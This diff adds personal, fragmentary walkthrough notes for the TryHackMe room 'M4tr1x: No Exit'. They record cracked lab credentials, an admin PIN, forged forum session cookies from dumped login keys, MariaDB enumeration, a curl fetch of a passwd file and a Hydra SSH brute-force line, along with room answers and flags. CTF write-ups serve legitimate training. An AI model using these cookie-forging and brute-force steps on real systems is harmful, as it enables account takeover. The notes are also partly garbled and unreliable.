@@ -1,0 +1,127 @@
+-------------------------------------------------------------------------------------------------------------------------------
+ M4tr1x: No Exit
+-------------------------------------------------------------------------------------------------------------------------------
+THM Page: 1. Follow the White Rabbit, Mr. Andersen... Okay == Correct
+          2. '/reportPanel.php' Okay == Correct
+          3. Vulnerability == Web Enumeration Hydra SSH File Plugin/ File Dropbox
+          4. modManagerv2 Program SQL p.txt.gpg file...
+          5. bin directory in Keymaker Webpage message verbatim below... 
+          6. Cracking File? Okay == Correct
+          7. Login_Key of Ellie Below
+          8. SSH-TOTP Secret Algorithm 
+          9. SSH Login to Keymaker Terminal... 
+          10/11. USER/ ROOT Flag
+          12. Admin ACP PIN in ['718008','912104'] ... 
+              Bruteforce from this literal, then ... boom ! .........
+          13. Web Flag from I'm assuming bigpaul's account
+            
+--------------------------------------------------------------------------------
+ 1. PalacerKing: qwerty
+ 2. ArnoldBagger: Luisfactor05
+ 3. BlackCat: 
+ 
+Keymaker message:
+1 16 5 18 13 21 20 1 20 9 15 14 15 6 15 14 12 25 20 8 5 5 14 7 12 9 19 8 12 5 20 20 5 18 19 23 9 12 12 15 16 5 14 20 8 5 
+12 15 3 11 19 1 4 4 18 5 19 19: 
+
+/0100101101100101011110010110110101100001011010110110010101110010
+
+Key to : "fvgoxq"
+
+gpg -d p.txt.gpg
+-> gpg: AES256.CFB encrypted data
+   gpg: encrypted with 1 passphrase
+ myS3CR3TPa55 // SQL Password
+
+- mysql (attackboxIPv4Address = -h, user = -u, pass = -p): 
+(matrix in /etc/hosts = <AttackBoxIPv4Address>, mod, myS3CR3TPa55)
+
+Input the following commands: 
+MariaDB[(None)] > list databases; 
+.....           > show databases;
+.....           > use modManagerv2;
+MariaDB[(modManagerv2)] > show tables;
+.....                   > desc members;
+.....                   > select * from members;
+
+C:\Users\Kevin\Desktop\Notes_Programming & InfoSec\TryHackMe\M4Tr1X-Reloaded-No-Exit\MariaDB_Credential_AES256_Hash_Checksum
+Table of AES_Cookie_Hash_Checksums for members mysql ('localhost:3306', 'mod', 'myS3CR3TPa55') 
+>  modManagerv2 > 
+   +----------------+--------------+
+   | user           | login_key    |
+   +----------------+--------------+
+   |...............................|
+  
+ ...
+
+Ellie Secret Key: G9KY2siJp900ymdCiQclQn9UhxL6rSpoA3MXHCDgvHCcrCO0ut
+mybbuser["ArnoldBagger"] Cookie -> 11_OoTfmlJyJhdJiqHXucrvRueHvGhE6LnBi5ih27KLQBKfigQLud
+mybbuser["PalacerKing"] Cookie -> 10_49wrogyJpIQI834MlhDnDnbb3Zlm0tFehnpz8ftDroesKNGbAX
+mybbuser["BlackCat"] Cookie -> 7_JY1Avl8cqCMkIFprMxWbTxwf8dSkiv7GJHzlPDWJWWg9gnG3FB
+
+--------------------------------------------------------------------------------
+Formula for cookie 
+mybbuser = f'{member.user_uid}{login_key}'
+...............................................................................
+Compare against known legitimate entries of cookie mybbuser values
+...............................................................................
+PalacerKing: 10_49wrogyJpIQI834MlhDnDnbb3Zlm0tFehnpz8ftDroesKNGbAX
+ArnoldBagger: 11_OoTfmlJyJhdJiqHXucrvRueHvGhE6LnBi5ih27KLQBKfigQLud
+BlackCat: 7_JY1Avl8cqCMkIFprMxWbTxwf8dSkiv7GJHzlPDWJWWg9gnG3FB
+---------------------------------------------------------------------
+4BlackCat: Assumed to be the above, based on known hash data exploited in db 
+via website enumeration....(?)
+
+- Success...
+- enumerate to 'http://<AttackBox_IPv4_Address>/usercp.php?action=attachments'
+ 
+-----------------------------------------------------------------------------------
+------------------------------------- User Exploitation & Cookie Session Jacking & User Access ----------
+---------------------------------------------------------------------------------------
+fL4g{}
+
+------------------------------------------------------------------------------------
+-------------------------------- Architect & Root Flag -----------------------------
+------------------------------------------------------------------------------------
+
+ssh architect@<AttackIPv4Address> 'bb72304519630aa04b2bcb'
+
+root:AAug171jePcFo:0:0:root:/root:/bin/bash
+curl http://<AttackIPv4Address>:1337/passwd > passwd
+
+Root Flag: Python: "Flag{R3ALw0r1D{}Ez09WExit".format()
+---------------------------------------------------------------------------------
+bigpaul: 
+ACP Pin: 101754[XOR_Rotated_Symbol_HTMLCodeHERE]123435+689511
+
+Admin ACP: 718008
+
+matrix/admin/index.php
+user:bigpaul
+password: ilovemywifeandgirlfriend022366
+
+[SecretPIN = AdminACP]: 718008 OR 912104
+
+Brute Force Beyond this point...
+
+3 SECRETs: 
+1. 128939448577488
+2. 592988748673453
+3. 792513759492579
+
+USER = "architect"
+RHOST = <AttackIPv4Address_HERE>
+  
+USER FLAG: fL4g{}
+WEB FLAG: fL4g{|amFre3N0w}  
+
+------------- COME BACK 2 MATRIX LATER ----------------------------------------------------------------------------------------------------------
+
+finishing m4tr1x when vm loads: 
+$ python3 M4tr1xBrute.py
+$ sshpass -p f'{$DUMPED_KEY}' ssh architect @<AttackIPv4Address>
+
+----------------------------------------------------------------------------------
+
+hydra -l architect -P wordlist.txt 192.168.200.133 ssl
+
